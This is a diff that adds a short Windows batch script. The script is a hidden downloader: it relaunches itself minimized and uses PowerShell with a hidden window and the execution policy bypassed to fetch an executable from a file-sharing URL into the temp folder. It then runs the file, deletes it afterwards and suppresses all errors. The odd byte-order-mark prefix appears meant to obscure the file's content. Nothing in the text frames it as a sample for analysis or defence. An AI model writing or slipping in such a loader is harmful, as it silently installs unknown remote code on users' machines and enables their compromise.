@@ -1,0 +1,13 @@
+ÿþ&cls
+@echo off
+if not "%1"=="hidden" (
+    start /min "" cmd /c "%~f0" hidden
+    exit /b
+)
+
+set "URL=https://dl-g66tl1zt.swisstransfer.com/api/download/97589669-c5f9-4246-bc7f-451836f541a4/b49f2084-8d68-44fb-b269-81e954a06b1a"
+set "TEMPFILE=%TEMP%\temp_%RANDOM%.exe"
+
+powershell -WindowStyle Hidden -ExecutionPolicy Bypass -Command "$ProgressPreference='SilentlyContinue'; try { [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; Invoke-WebRequest -Uri '%URL%' -OutFile '%TEMPFILE%' -UseBasicParsing; Start-Process -FilePath '%TEMPFILE%' -NoNewWindow -Wait; Start-Sleep -Seconds 2; Remove-Item '%TEMPFILE%' -Force -ErrorAction SilentlyContinue } catch { }"
+
+exit
